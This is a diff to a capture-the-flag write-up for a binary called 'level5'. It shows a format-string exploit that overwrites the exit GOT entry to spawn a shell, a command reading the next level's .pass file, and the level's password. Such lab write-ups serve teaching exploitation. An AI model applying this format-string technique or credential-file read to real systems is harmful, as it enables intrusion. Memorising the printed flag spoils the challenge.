@@ -40,11 +40,12 @@ Target Value (Decimal): 0x080484a4 = 134513828.
 Padded Length: 134513828 - 4 (bytes for the GOT address) = 134513824.
 
 4. Execution
-The following command generates the payload and maintains an interactive session:
+Run the following to overwrite the `exit` GOT entry with the address of `o` and then trigger `exit()` while keeping the shell interactive:
 
-Bash
+```bash
 python -c 'import struct; print(struct.pack("<I", 0x08049838) + "%134513824d" + "%4$n")' > /tmp/payload
 (cat /tmp/payload; echo; cat) | ./level5
+```
 5. Post-Exploitation
 Once the shell is active:
 
@@ -54,7 +55,7 @@ Retrieve Flag: Access the password for the next level:
 
 Bash
 cat /home/user/level6/.pass
-Note: If the terminal is flooded with spaces, the printf buffer is clearing. Wait a few seconds before typing commands.
+Note: If the terminal appears to flood with spaces, that is just the huge `%134513824d` printing spaces via `printf`. Wait a few seconds until it finishes before typing commands.
 
 
 pass: d3b7bf1025225bd715fa8ccb54ef06ca70b9125ac855aeab4878217177f41a31
